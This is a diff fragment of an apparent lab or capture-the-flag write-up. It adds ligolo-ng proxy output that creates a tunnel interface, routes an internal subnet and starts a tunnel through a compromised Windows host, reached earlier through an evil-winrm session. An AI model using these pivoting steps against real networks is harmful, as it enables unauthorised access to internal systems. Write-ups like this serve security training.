@@ -167,7 +167,16 @@ evil-winrm-py PS C:\ProgramData> .\agent.exe -connect 10.200.145.234:11601 --ret
 Ill then send the connection from the server back to my attackbox proxy
 
 ```python
+[Agent : EC2AMAZ-IIE0STR\j.smith@EC2AMAZ-IIE0STR] » ifcreate --name ligolo
+INFO[0112] Creating a new ligolo interface...           
+INFO[0112] Interface created!  
 
+[Agent : EC2AMAZ-IIE0STR\j.smith@EC2AMAZ-IIE0STR] » route_add --name ligolo --route 10.1.150.0/24
+INFO[0057] Route created.                               
+[Agent : EC2AMAZ-IIE0STR\j.smith@EC2AMAZ-IIE0STR] » start
+INFO[0063] Starting tunnel to EC2AMAZ-IIE0STR\j.smith@EC2AMAZ-IIE0STR (12ffebca30b5) 
 ```
+
+So ill create the interface on my attackbox proxy
 
 
